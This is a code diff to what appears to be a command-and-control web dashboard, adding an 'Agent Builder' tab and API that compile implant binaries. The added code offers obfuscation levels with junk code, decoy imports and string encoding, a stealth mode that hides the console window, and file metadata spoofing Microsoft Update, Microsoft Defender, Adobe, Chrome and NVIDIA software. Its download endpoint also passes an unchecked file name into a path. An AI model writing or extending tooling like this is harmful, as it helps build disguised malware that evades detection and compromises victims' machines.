@@ -15,8 +15,11 @@ from pathlib import Path
 import sys
 import json
 import time
+import threading
+import subprocess
+import uuid
 
-# Add project root to path
+# Add project root to path (kept as Path for use in build API)
 project_root = Path(__file__).parent.parent
 if str(project_root) not in sys.path:
     sys.path.insert(0, str(project_root))
@@ -69,6 +72,9 @@ web_cli_client = WebCLIClient(cli_server)
 
 # Store terminal sessions (session_id -> state)
 terminal_sessions = {}
+
+# In-memory build job tracking: build_id -> {status, log, output_file}
+_build_jobs = {}
 
 
 @socketio.on('connect')
@@ -511,6 +517,98 @@ def api_download_file(filename):
             'success': False,
             'error': str(e)
         }), 500
+
+
+@app.route('/api/build', methods=['POST'])
+def api_build():
+    """Start an agent build job (runs in background thread)"""
+    try:
+        data = request.get_json() or {}
+
+        master_sheet = data.get('master_sheet', MASTER_SHEET_ID)
+        if not master_sheet:
+            return jsonify({'success': False, 'error': 'master_sheet required'}), 400
+
+        name = data.get('name', 'agent')
+        platform = data.get('platform', 'current')
+        obfuscation = str(data.get('obfuscation', 2))
+        stealth = bool(data.get('stealth', False))
+        metadata_template = data.get('metadata_template', 'microsoft_update')
+
+        build_id = str(uuid.uuid4())[:8]
+        _build_jobs[build_id] = {
+            'status': 'running',
+            'log': [],
+            'output_file': None,
+        }
+
+        def _run_build():
+            build_script = str(project_root / 'builder' / 'build_cli.py')
+            cmd = [
+                'python3', build_script, 'build',
+                '--master-sheet', master_sheet,
+                '--name', name,
+                '--platform', platform,
+                '--obfuscation', obfuscation,
+                '--metadata-template', metadata_template,
+            ]
+            if stealth:
+                cmd.append('--stealth')
+
+            try:
+                proc = subprocess.Popen(
+                    cmd,
+                    stdout=subprocess.PIPE,
+                    stderr=subprocess.STDOUT,
+                    text=True,
+                    cwd=str(project_root),
+                )
+                for line in proc.stdout:
+                    _build_jobs[build_id]['log'].append(line.rstrip())
+                proc.wait()
+
+                if proc.returncode == 0:
+                    _build_jobs[build_id]['status'] = 'completed'
+                    # Find the output binary
+                    dist_dir = project_root / 'build_output' / 'dist'
+                    if dist_dir.exists():
+                        candidates = sorted(dist_dir.iterdir(), key=lambda p: p.stat().st_mtime, reverse=True)
+                        bins = [p for p in candidates if p.is_file() and not p.suffix == '.json']
+                        if bins:
+                            _build_jobs[build_id]['output_file'] = bins[0].name
+                else:
+                    _build_jobs[build_id]['status'] = 'failed'
+            except Exception as e:
+                _build_jobs[build_id]['log'].append(f'[!] Build error: {e}')
+                _build_jobs[build_id]['status'] = 'failed'
+
+        threading.Thread(target=_run_build, daemon=True).start()
+
+        return jsonify({'success': True, 'build_id': build_id})
+
+    except Exception as e:
+        return jsonify({'success': False, 'error': str(e)}), 500
+
+
+@app.route('/api/build/status/<build_id>')
+def api_build_status(build_id):
+    """Poll build job status and log"""
+    job = _build_jobs.get(build_id)
+    if not job:
+        return jsonify({'success': False, 'error': 'Build job not found'}), 404
+    return jsonify({'success': True, **job})
+
+
+@app.route('/api/build/download/<filename>')
+def api_build_download(filename):
+    """Download a built agent binary"""
+    try:
+        filepath = project_root / 'build_output' / 'dist' / filename
+        if not filepath.exists():
+            return jsonify({'success': False, 'error': 'File not found'}), 404
+        return send_file(str(filepath), as_attachment=True)
+    except Exception as e:
+        return jsonify({'success': False, 'error': str(e)}), 500
 
 
 def format_bytes(size):
@@ -982,10 +1080,11 @@ def get_dashboard_html():
         <!-- Main Content -->
         <div class="terminal-container">
             <div class="terminal-tabs">
-                <button class="terminal-tab active" onclick="switchTab('terminal')">🖥️ Terminal</button>
-                <button class="terminal-tab" onclick="switchTab('dashboard')">📊 Dashboard</button>
-                <button class="terminal-tab" onclick="switchTab('tasks')">📋 Tasks</button>
-                <button class="terminal-tab" onclick="switchTab('files')">📁 Files</button>
+                <button class="terminal-tab active" onclick="switchTab('terminal', event)">🖥️ Terminal</button>
+                <button class="terminal-tab" onclick="switchTab('dashboard', event)">📊 Dashboard</button>
+                <button class="terminal-tab" onclick="switchTab('tasks', event)">📋 Tasks</button>
+                <button class="terminal-tab" onclick="switchTab('files', event)">📁 Files</button>
+                <button class="terminal-tab" onclick="switchTab('builder', event)">🔨 Builder</button>
             </div>
 
             <!-- Terminal Tab -->
@@ -1084,6 +1183,78 @@ def get_dashboard_html():
                                 <tr><td colspan="4" style="text-align: center; color: #888;">Loading...</td></tr>
                             </tbody>
                         </table>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Builder Tab -->
+            <div class="tab-content" id="builder-tab">
+                <div class="dashboard-view">
+                    <div class="data-table" style="margin-bottom: 20px;">
+                        <h3>🔨 Agent Builder</h3>
+                        <div style="padding: 20px;">
+                            <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-bottom: 20px;">
+                                <div>
+                                    <label style="color: #888; font-size: 12px; text-transform: uppercase; display: block; margin-bottom: 5px;">Master Sheet ID *</label>
+                                    <input type="text" id="buildMasterSheet" placeholder="1hI8dd_Mkn0d90uzi0cP_ih3D7IbrbK5P8cDNoxKfZ4U"
+                                        style="width: 100%; background: #0a0a0a; border: 1px solid #555; color: #fff; padding: 8px 10px; border-radius: 4px; font-family: monospace; font-size: 12px;" />
+                                </div>
+                                <div>
+                                    <label style="color: #888; font-size: 12px; text-transform: uppercase; display: block; margin-bottom: 5px;">Agent Name</label>
+                                    <input type="text" id="buildName" value="agent"
+                                        style="width: 100%; background: #0a0a0a; border: 1px solid #555; color: #fff; padding: 8px 10px; border-radius: 4px; font-family: monospace; font-size: 12px;" />
+                                </div>
+                                <div>
+                                    <label style="color: #888; font-size: 12px; text-transform: uppercase; display: block; margin-bottom: 5px;">Target Platform</label>
+                                    <select id="buildPlatform" style="width: 100%; background: #0a0a0a; border: 1px solid #555; color: #fff; padding: 8px 10px; border-radius: 4px;">
+                                        <option value="current" selected>Current platform (this server)</option>
+                                        <option value="windows">Windows .exe (via Wine — Linux only)</option>
+                                    </select>
+                                </div>
+                                <div>
+                                    <label style="color: #888; font-size: 12px; text-transform: uppercase; display: block; margin-bottom: 5px;">Obfuscation Level</label>
+                                    <select id="buildObfuscation" style="width: 100%; background: #0a0a0a; border: 1px solid #555; color: #fff; padding: 8px 10px; border-radius: 4px;">
+                                        <option value="1">1 — Basic (junk code)</option>
+                                        <option value="2" selected>2 — Medium (+ decoy imports)</option>
+                                        <option value="3">3 — Maximum (+ string encoding)</option>
+                                    </select>
+                                </div>
+                                <div>
+                                    <label style="color: #888; font-size: 12px; text-transform: uppercase; display: block; margin-bottom: 5px;">Windows Metadata Template</label>
+                                    <select id="buildMetadata" style="width: 100%; background: #0a0a0a; border: 1px solid #555; color: #fff; padding: 8px 10px; border-radius: 4px;">
+                                        <option value="microsoft_update" selected>Microsoft Update Service</option>
+                                        <option value="microsoft_defender">Microsoft Defender</option>
+                                        <option value="adobe_updater">Adobe Updater</option>
+                                        <option value="chrome_updater">Chrome Updater</option>
+                                        <option value="nvidia_driver">NVIDIA Driver</option>
+                                        <option value="generic_system">Generic System</option>
+                                        <option value="none">None (no spoofing)</option>
+                                    </select>
+                                </div>
+                            </div>
+                            <div style="margin-bottom: 20px;">
+                                <label style="display: flex; align-items: center; gap: 10px; color: #e0e0e0; cursor: pointer;">
+                                    <input type="checkbox" id="buildStealth" style="width: 16px; height: 16px; accent-color: #00ff00;" />
+                                    <span>Stealth mode (no console window on Windows, max obfuscation)</span>
+                                </label>
+                            </div>
+                            <div style="display: flex; gap: 10px; align-items: center;">
+                                <button class="btn" onclick="startBuild()" id="buildBtn">🔨 Build Agent</button>
+                                <span style="color: #888; font-size: 12px;">Builds for current platform only — run on Windows/Linux/macOS separately for each target</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="data-table" id="buildOutputCard" style="display: none;">
+                        <h3>Build Output</h3>
+                        <div style="padding: 20px;">
+                            <div style="display: flex; align-items: center; gap: 10px; margin-bottom: 15px;">
+                                <span id="buildStatusBadge" style="padding: 4px 10px; border-radius: 4px; font-size: 12px; font-weight: 600;">Running</span>
+                                <span id="buildJobId" style="color: #888; font-size: 12px; font-family: monospace;"></span>
+                                <span id="buildOutputFile" style="margin-left: auto;"></span>
+                            </div>
+                            <pre id="buildLog" style="background: #0a0a0a; padding: 15px; border-radius: 4px; font-family: monospace; font-size: 12px; color: #e0e0e0; max-height: 400px; overflow-y: auto; white-space: pre-wrap;"></pre>
+                        </div>
                     </div>
                 </div>
             </div>
@@ -1374,23 +1545,105 @@ def get_dashboard_html():
         }
 
         // Tab switching
-        function switchTab(tabName) {
-            // Update tab buttons
-            document.querySelectorAll('.terminal-tab').forEach(btn => {
-                btn.classList.remove('active');
-            });
-            event.target.classList.add('active');
+        function switchTab(tabName, evt) {
+            document.querySelectorAll('.terminal-tab').forEach(btn => btn.classList.remove('active'));
+            if (evt && evt.target) evt.target.classList.add('active');
 
-            // Update tab content
-            document.querySelectorAll('.tab-content').forEach(tab => {
-                tab.classList.remove('active');
-            });
+            document.querySelectorAll('.tab-content').forEach(tab => tab.classList.remove('active'));
             document.getElementById(`${tabName}-tab`).classList.add('active');
 
-            // Load data for tab
             if (tabName === 'dashboard') loadDashboardData();
             else if (tabName === 'tasks') loadTasksData();
             else if (tabName === 'files') loadFilesData();
+        }
+
+        // ── Builder ──────────────────────────────────────────────────
+        let _buildPollTimer = null;
+
+        function startBuild() {
+            const masterSheet = document.getElementById('buildMasterSheet').value.trim();
+            const name = document.getElementById('buildName').value.trim() || 'agent';
+            const platform = document.getElementById('buildPlatform').value;
+            const obfuscation = parseInt(document.getElementById('buildObfuscation').value);
+            const stealth = document.getElementById('buildStealth').checked;
+            const metadata = document.getElementById('buildMetadata').value;
+
+            if (!masterSheet) {
+                alert('Master Sheet ID is required');
+                return;
+            }
+
+            document.getElementById('buildBtn').disabled = true;
+            document.getElementById('buildBtn').textContent = '⏳ Building...';
+            document.getElementById('buildOutputCard').style.display = 'block';
+            document.getElementById('buildLog').textContent = '';
+            document.getElementById('buildOutputFile').innerHTML = '';
+
+            const badge = document.getElementById('buildStatusBadge');
+            badge.textContent = 'Running';
+            badge.style.background = '#ffaa00';
+            badge.style.color = '#000';
+
+            fetch('/api/build', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({master_sheet: masterSheet, name, platform, obfuscation, stealth, metadata_template: metadata})
+            })
+            .then(r => r.json())
+            .then(data => {
+                if (!data.success) {
+                    showBuildError(data.error);
+                    return;
+                }
+                const buildId = data.build_id;
+                document.getElementById('buildJobId').textContent = `Build: ${buildId}`;
+                if (_buildPollTimer) clearInterval(_buildPollTimer);
+                _buildPollTimer = setInterval(() => pollBuildStatus(buildId), 1500);
+            })
+            .catch(err => showBuildError(String(err)));
+        }
+
+        function pollBuildStatus(buildId) {
+            fetch(`/api/build/status/${buildId}`)
+                .then(r => r.json())
+                .then(data => {
+                    if (!data.success) return;
+                    const log = document.getElementById('buildLog');
+                    log.textContent = (data.log || []).join('\\n');
+                    log.scrollTop = log.scrollHeight;
+
+                    if (data.status !== 'running') {
+                        clearInterval(_buildPollTimer);
+                        _buildPollTimer = null;
+                        document.getElementById('buildBtn').disabled = false;
+                        document.getElementById('buildBtn').textContent = '🔨 Build Agent';
+
+                        const badge = document.getElementById('buildStatusBadge');
+                        if (data.status === 'completed') {
+                            badge.textContent = '✅ Completed';
+                            badge.style.background = '#00ff00';
+                            badge.style.color = '#000';
+                            if (data.output_file) {
+                                document.getElementById('buildOutputFile').innerHTML =
+                                    `<a href="/api/build/download/${data.output_file}" style="color:#00ff00; font-weight:600;" download>⬇ Download ${data.output_file}</a>`;
+                            }
+                        } else {
+                            badge.textContent = '❌ Failed';
+                            badge.style.background = '#ff4444';
+                            badge.style.color = '#fff';
+                        }
+                    }
+                });
+        }
+
+        function showBuildError(msg) {
+            document.getElementById('buildBtn').disabled = false;
+            document.getElementById('buildBtn').textContent = '🔨 Build Agent';
+            const badge = document.getElementById('buildStatusBadge');
+            badge.textContent = '❌ Error';
+            badge.style.background = '#ff4444';
+            badge.style.color = '#fff';
+            document.getElementById('buildLog').textContent = msg;
         }
 
         // Load sidebar agents
